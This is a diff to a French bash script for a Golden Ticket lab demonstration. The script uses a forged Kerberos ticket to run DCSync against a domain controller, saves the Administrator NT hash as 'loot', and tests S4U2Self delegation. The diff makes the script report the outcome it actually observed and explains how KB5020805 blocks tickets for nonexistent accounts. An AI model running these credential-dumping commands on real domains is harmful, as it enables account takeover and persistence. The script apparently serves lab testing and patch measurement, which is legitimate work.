@@ -127,13 +127,29 @@ trace '22-dcsync-administrator' \
     secretsdump.py -k -no-pass -just-dc-user Administrator "$DC_FQDN"
 
 ADMIN_NT=$(grep -m1 '^Administrator:' "$DOSSIER_PREUVES/22-dcsync-administrator.txt" 2>/dev/null | cut -d: -f4)
+
+# CE QUI SUIT EST UNE OBSERVATION, PAS UNE AFFIRMATION.
+#
+# ce_que_ca_prouve etait appele hors du test : la replication pouvait echouer
+# sur KDC_ERR_TGT_REVOKED, aucun condensat n'etre obtenu, et le script
+# annoncer malgre tout « un compte INEXISTANT vient de repliquer les secrets
+# du domaine ». secretsdump.py sort d'ailleurs en 0 apres un echec DRSUAPI,
+# donc trace ne voyait rien et la phase etait classee REUSSIE. Une preuve qui
+# affirme un resultat que sa propre trace contredit n'est pas citable.
+REPLICATION_OK=0
 if [ -n "$ADMIN_NT" ]; then
+    REPLICATION_OK=1
     log ''
     log "Condensat NT de l'administrateur : $ADMIN_NT" VULN
     butin_ecrire 'ADMIN_NT' "$ADMIN_NT"
+    ce_que_ca_prouve "Un compte INEXISTANT vient de repliquer les secrets du domaine."
+else
+    log ''
+    log 'Replication REFUSEE : aucun condensat obtenu.' WARN
+    grep -m1 'KDC_ERR\|SessionError' "$DOSSIER_PREUVES/22-dcsync-administrator.txt" 2>/dev/null \
+        | sed 's/^/  /' || true
+    ce_que_ca_prouve "Le controleur a refuse le ticket forge : voir l'analyse ci-dessous."
 fi
-
-ce_que_ca_prouve "Un compte INEXISTANT vient de repliquer les secrets du domaine."
 
 # --------------------------------------------------------------------------
 # 5. La limite du ticket forge
@@ -157,17 +173,44 @@ if command -v getST.py >/dev/null 2>&1; then
             -dc-ip "$DC_IP"
 fi
 
-log 'Attendu : KDC_ERR_TGT_REVOKED sur S4U2Self.'
+DELEGATION_OK=0
+if grep -q 'Saving ticket in' "$DOSSIER_PREUVES/23-limite-s4u2self.txt" 2>/dev/null; then
+    DELEGATION_OK=1
+fi
+
+log ''
 log 'La validation PAC_REQUESTOR, introduite par KB5020805 en novembre 2022,'
-log 'exige que le compte demandeur EXISTE reellement. La replication passe,'
-log "la delegation non : le correctif de l'editeur a reduit la portee de la"
-log 'technique sans la supprimer.'
+log 'exige que le compte demandeur EXISTE reellement dans l annuaire.'
+log ''
+
+# Trois etats possibles, et on dit lequel a ete OBSERVE. L'ancien texte
+# annoncait le deuxieme dans tous les cas.
+if [ "$REPLICATION_OK" = '1' ] && [ "$DELEGATION_OK" = '0' ]; then
+    log 'OBSERVE : la replication passe, la delegation non. Le correctif de' VULN
+    log "l'editeur a reduit la portee de la technique sans la supprimer." VULN
+elif [ "$REPLICATION_OK" = '0' ] && [ "$DELEGATION_OK" = '0' ]; then
+    log 'OBSERVE : ce controleur refuse le ticket forge DES LA REPLICATION,' OK
+    log 'et pas seulement sur la delegation. PAC_REQUESTOR bloque ici toute' OK
+    log 'utilisation d un ticket forge au nom d un compte inexistant.' OK
+    log ''
+    log 'Pour demontrer le Golden Ticket sur ce controleur, forger le ticket' INFO
+    log "au nom d'un compte REEL : PAC_REQUESTOR est alors satisfait." INFO
+else
+    log 'OBSERVE : replication ET delegation acceptees. Ce controleur ne' VULN
+    log 'applique pas KB5020805.' VULN
+fi
 
 # --------------------------------------------------------------------------
 log ''
 log '--- Bilan ---'
-log "Persistance etablie : tant que krbtgt n'est pas reinitialise DEUX FOIS," VULN
-log "a dix heures d'intervalle, ce ticket reste valable." VULN
+if [ "$REPLICATION_OK" = '1' ] || [ "$DELEGATION_OK" = '1' ]; then
+    log "Persistance etablie : tant que krbtgt n'est pas reinitialise DEUX FOIS," VULN
+    log "a dix heures d'intervalle, ce ticket reste valable." VULN
+else
+    log 'Aucune persistance etablie sur ce controleur : le ticket forge au nom' OK
+    log "d'un compte inexistant a ete refuse. C'est un RESULTAT, pas un echec" OK
+    log 'de la manipulation -- il mesure l effet de KB5020805.' OK
+fi
 log ''
 log 'Une seule reinitialisation ne suffit pas : le controleur accepte encore'
 log "les tickets signes avec la cle precedente. C'est la raison pour"
@@ -175,3 +218,10 @@ log "laquelle le script de durcissement ne l'automatise PAS -- l'operation"
 log 'invalide toutes les sessions en cours et doit rester supervisee.'
 log ''
 log "Preuves : $DOSSIER_PREUVES"
+
+# Convention des codes de sortie, cf. campagne-complete.sh :
+#   0 l'attaque a abouti   2 l'attaque a ete bloquee   1+ la phase a plante
+if [ "$REPLICATION_OK" = '1' ] || [ "$DELEGATION_OK" = '1' ]; then
+    exit 0
+fi
+exit 2
